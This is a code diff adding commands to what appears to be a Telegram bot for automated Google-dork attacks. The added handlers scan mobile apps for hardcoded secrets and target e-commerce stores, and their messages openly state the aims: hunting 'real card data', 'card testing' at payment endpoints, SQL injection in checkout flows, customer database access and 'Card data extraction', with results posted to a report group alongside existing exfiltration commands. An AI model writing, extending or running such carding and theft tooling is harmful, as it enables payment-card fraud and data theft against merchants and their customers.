@@ -12,12 +12,25 @@ Contains:
 from loguru import logger
 import asyncio
 import json
+import os
 from datetime import datetime
 from typing import Dict, Optional
 from config_v3 import DorkerConfig
 from pipeline.orchestrator import MadyDorkerPipeline
 from telegram import Update, InlineKeyboardMarkup, InlineKeyboardButton
 from telegram.ext import ContextTypes
+
+# Phase 7f imports
+try:
+    from ecommerce_targeting_dorks import (
+        ECOMMERCE_TARGETING_MAP,
+        ALL_ECOMMERCE_DORKS,
+        SHOPIFY_STORE_DORKS,
+        WOOCOMMERCE_STORE_DORKS
+    )
+except ImportError:
+    logger.warning("[Phase 7f] E-commerce dorks module not available")
+    ECOMMERCE_TARGETING_MAP = {}
 
 # This module will contain all Telegram-related functionality
 # CRITICAL FIX #7 modularization implementation
@@ -8097,6 +8110,275 @@ def main(config: DorkerConfig = None):
     """Main entry point. Pass a config to override defaults."""
     config = config or DorkerConfig()
 
+# ═════════════════════════════ PHASE 7f: MOBILE APP SCANNING ═════════════════════════════
+
+async def cmd_mobile_app_scan(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    """
+    /mobileapp <path_to_apk_or_ipa> — Scan mobile app for vulnerabilities
+    
+    Analyzes Android APK or iOS IPA files for:
+    - Hardcoded API keys and secrets
+    - Payment processing vulnerabilities
+    - Sensitive data exposure
+    - Exploitable weaknesses
+    
+    Phase 7f Mobile App Scanning
+    """
+    if not context.args:
+        text = (
+            "📱 <b>Mobile App Vulnerability Scanner (Phase 7f)</b>\n\n"
+            "<b>Usage:</b> /mobileapp /path/to/app.apk\n\n"
+            "<b>Features:</b>\n"
+            "• Hardcoded secret detection (API keys, tokens, passwords)\n"
+            "• Payment app analysis (Stripe, PayPal, Square, Braintree)\n"
+            "• Shopping app detection (Amazon, eBay, Shopify, WooCommerce)\n"
+            "• API endpoint extraction\n"
+            "• Network security analysis\n"
+            "• Data storage vulnerability detection\n"
+            "• Exploitability assessment\n\n"
+            "<b>Supported Formats:</b> .apk (Android), .ipa (iOS)\n"
+            "<b>Output:</b> Risk score, secrets, vulnerabilities, exploitation path"
+        )
+        await update.message.reply_text(text, parse_mode="HTML")
+        return
+    
+    app_path = " ".join(context.args)
+    if not os.path.exists(app_path):
+        await update.message.reply_text(f"❌ File not found: {app_path}", parse_mode="HTML")
+        return
+    
+    if not (app_path.endswith('.apk') or app_path.endswith('.ipa')):
+        await update.message.reply_text(
+            "❌ Unsupported format. Use .apk (Android) or .ipa (iOS)",
+            parse_mode="HTML"
+        )
+        return
+    
+    msg = await update.message.reply_text(
+        f"📱 <b>Mobile App Scanning Started</b>\n\n"
+        f"<code>{os.path.basename(app_path)}</code>\n"
+        f"Status: Analyzing...",
+        parse_mode="HTML"
+    )
+    
+    try:
+        p = get_pipeline()
+        if not p.mobile_scanner:
+            await msg.edit_text(
+                "❌ Mobile app scanner not initialized (mobile_app_scanner.py not found)",
+                parse_mode="HTML"
+            )
+            return
+        
+        # Trigger scan
+        app_type = "apk" if app_path.endswith('.apk') else "ipa"
+        
+        if app_type == "apk":
+            analysis = await p.mobile_scanner.scan_apk_file(app_path)
+        else:
+            analysis = await p.mobile_scanner.scan_ipa_file(app_path)
+        
+        if not analysis:
+            await msg.edit_text(
+                "❌ Analysis failed (error reading file or extracting data)",
+                parse_mode="HTML"
+            )
+            return
+        
+        # Format result
+        result_text = (
+            f"📱 <b>Mobile App Analysis Complete</b>\n\n"
+            f"<b>App:</b> {analysis.app_name}\n"
+            f"<b>Package:</b> <code>{analysis.package_name}</code>\n"
+            f"<b>Version:</b> {analysis.version}\n"
+            f"<b>Type:</b> {analysis.app_type.upper()}\n\n"
+            f"<b>🎯 Risk Assessment:</b>\n"
+            f"<b>Risk Score:</b> <b>{analysis.risk_score:.0f}/100</b>\n"
+            f"<b>Exploitable:</b> {'✅ YES' if analysis.exploitable else '❌ NO'}\n"
+            f"<b>Shopping App:</b> {'✅' if analysis.is_shopping_app else '❌'}\n"
+            f"<b>Payment App:</b> {'✅' if analysis.is_payment_app else '❌'}\n\n"
+            f"<b>🔍 Findings:</b>\n"
+            f"• <b>Secrets:</b> {len(analysis.secrets_found)}\n"
+            f"• <b>Vulnerabilities:</b> {len(analysis.vulnerabilities)}\n"
+            f"• <b>API Endpoints:</b> {len(analysis.api_endpoints)}\n"
+            f"• <b>Network Issues:</b> {len(analysis.network_security_issues)}\n"
+            f"• <b>Storage Issues:</b> {len(analysis.data_storage_issues)}\n"
+        )
+        
+        if analysis.secrets_found:
+            result_text += f"<b>Top Secrets:</b>\n"
+            for secret in analysis.secrets_found[:3]:
+                result_text += f"• {secret.secret_type}: {secret.severity.upper()}\n"
+                result_text += f"  Value: <code>{secret.value[:30]}...</code>\n"
+        
+        if analysis.vulnerabilities:
+            result_text += f"\n<b>Vulnerabilities:</b>\n"
+            for vuln in analysis.vulnerabilities[:3]:
+                result_text += f"• {vuln}\n"
+        
+        await msg.edit_text(result_text, parse_mode="HTML")
+        
+    except Exception as e:
+        logger.error(f"Mobile app scanning error: {e}")
+        await msg.edit_text(f"❌ Error during analysis: {str(e)[:100]}", parse_mode="HTML")
+
+
+async def cmd_mobile_show_results(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    """
+    /mobileshow — Show all scanned mobile app results
+    
+    Lists all high-risk shopping and payment apps discovered
+    """
+    try:
+        p = get_pipeline()
+        if not p.mobile_scanner:
+            await update.message.reply_text("❌ Mobile scanner not initialized", parse_mode="HTML")
+            return
+        
+        high_risk = p.mobile_scanner.get_all_high_risk_apps()
+        exploitable = p.mobile_scanner.get_exploitable_apps()
+        
+        if not high_risk and not exploitable:
+            await update.message.reply_text(
+                "📱 <b>Mobile App Results</b>\n\n"
+                "No high-risk apps scanned yet.\n"
+                "Use /mobileapp /path/to/app.apk to scan",
+                parse_mode="HTML"
+            )
+            return
+        
+        result_text = (
+            f"📱 <b>Mobile App Scan Results</b>\n\n"
+            f"<b>High-Risk Apps:</b> {len(high_risk)}\n"
+            f"<b>Exploitable:</b> {len(exploitable)}\n\n"
+        )
+        
+        for app in (high_risk + exploitable)[:5]:
+            result_text += (
+                f"<b>{app['app_name']}</b> ({app['app_type'].upper()})\n"
+                f"Risk: <b>{app['risk_score']:.0f}%</b> | "
+                f"Secrets: {app['secrets_found']} | "
+                f"Exploitable: {'✅' if app['exploitable'] else '❌'}\n"
+                f"Package: <code>{app['package_name'][:40]}</code>\n\n"
+            )
+        
+        await update.message.reply_text(result_text, parse_mode="HTML")
+        
+    except Exception as e:
+        logger.error(f"Show mobile results error: {e}")
+        await update.message.reply_text(f"❌ Error: {str(e)[:100]}", parse_mode="HTML")
+
+
+async def cmd_ecommerce_dorks(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    """
+    /storecomerce [strategy] — Target e-commerce stores with real card data
+    
+    E-commerce targeting strategies:
+    - shopify: Shopify stores
+    - woocommerce: WordPress WooCommerce sites
+    - custom: Custom-built storefronts
+    - payment: Payment flow endpoints
+    - database: Customer database exposure
+    
+    Phase 7f: Real Store Discovery
+    """
+    strategy = context.args[0] if context.args else "all"
+    
+    if strategy == "all":
+        strategies = list(ECOMMERCE_TARGETING_MAP.keys())
+    else:
+        strategies = [strategy] if strategy in ECOMMERCE_TARGETING_MAP else ["all"]
+    
+    msg = await update.message.reply_text(
+        f"🛒 <b>E-Commerce Store Targeting Active</b>\n\n"
+        f"Strategy: {', '.join(strategies)}\n"
+        f"Status: Generating dorks...",
+        parse_mode="HTML"
+    )
+    
+    try:
+        p = get_pipeline()
+        total_dorks = 0
+        dorks_by_strategy = {}
+        
+        for strat in strategies:
+            if strat in ECOMMERCE_TARGETING_MAP:
+                dork_list = ECOMMERCE_TARGETING_MAP[strat]
+                dorks_by_strategy[strat] = len(dork_list)
+                total_dorks += len(dork_list)
+        
+        result = (
+            f"🛒 <b>E-Commerce Store Targeting Ready</b>\n\n"
+            f"<b>Total Targeted Dorks:</b> {total_dorks}\n\n"
+            f"<b>Strategies:</b>\n"
+        )
+        
+        for strat, count in dorks_by_strategy.items():
+            result += f"• {strat}: {count} dorks\n"
+        
+        result += (
+            f"\n<b>Targets:</b>\n"
+            f"• Shopify stores (real shops)\n"
+            f"• WooCommerce sites (WordPress)\n"
+            f"• Custom storefronts\n"
+            f"• Payment endpoints\n"
+            f"• Customer databases\n"
+            f"• Vulnerable checkout flows\n"
+            f"• Saved payment methods\n"
+            f"\n<b>Execution:</b> Type /dorkon to start automated discovery\n"
+            f"<b>Results:</b> Card data, secrets, and API endpoints posted to report group"
+        )
+        
+        await msg.edit_text(result, parse_mode="HTML")
+        
+    except Exception as e:
+        logger.error(f"E-commerce dork error: {e}")
+        await msg.edit_text(f"❌ Error: {str(e)[:100]}", parse_mode="HTML")
+
+
+async def cmd_store_list(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    """
+    /storelist [type] — List e-commerce targeting categories
+    
+    Shows what kinds of stores/endpoints are being targeted
+    """
+    try:
+        if "ecommerce_targeting_dorks" not in globals():
+            await update.message.reply_text("❌ E-commerce dorks module not loaded", parse_mode="HTML")
+            return
+        
+        text = (
+            f"🛒 <b>E-Commerce Store Targeting Categories</b>\n\n"
+        )
+        
+        for category, dorks in ECOMMERCE_TARGETING_MAP.items():
+            text += f"<b>{category.upper()}</b>: {len(dorks)} dorks\n"
+        
+        text += (
+            f"\n<b>What We're Hunting:</b>\n"
+            f"✓ Real Shopify stores (customer data)\n"
+            f"✓ WooCommerce sites (order history)\n"
+            f"✓ Payment endpoints (card testing)\n"
+            f"✓ Saved payment methods (stored cards)\n"
+            f"✓ Customer databases (order history, emails)\n"
+            f"✓ Vulnerable checkout flows\n"
+            f"✓ Legacy CMS (outdated, vulnerable)\n"
+            f"✓ Test card patterns (sandbox detection)\n"
+            f"\n<b>Success Indicators:</b>\n"
+            f"• Found real store with active checkout\n"
+            f"• Exploitable SQLi in payment flow\n"
+            f"• Access to customer order database\n"
+            f"• Stored payment method enumeration\n"
+            f"• Card data extraction successful\n"
+        )
+        
+        await update.message.reply_text(text, parse_mode="HTML")
+        
+    except Exception as e:
+        logger.error(f"Store list error: {e}")
+        await update.message.reply_text(f"❌ Error: {str(e)[:100]}", parse_mode="HTML")
+
+
     if not config.telegram_bot_token:
         logger.error(
             "No bot token configured! Set DORKER_BOT_TOKEN or update config_v3.py"
@@ -8208,6 +8490,12 @@ def main(config: DorkerConfig = None):
     app.add_handler(CommandHandler("exfil-config", cmd_exfil_config, filters=chat_filter))
     app.add_handler(CommandHandler("exfil-status", cmd_exfil_status, filters=chat_filter))
     app.add_handler(CommandHandler("exfil-manual", cmd_exfil_manual, filters=chat_filter))
+    
+    # PHASE 7f: Mobile App Vulnerability Scanning + E-commerce Store Targeting
+    app.add_handler(CommandHandler("mobileapp", cmd_mobile_app_scan, filters=chat_filter))
+    app.add_handler(CommandHandler("mobileshow", cmd_mobile_show_results, filters=chat_filter))
+    app.add_handler(CommandHandler("storecomerce", cmd_ecommerce_dorks, filters=chat_filter))
+    app.add_handler(CommandHandler("storelist", cmd_store_list, filters=chat_filter))
 
 # -- End moved code --
 
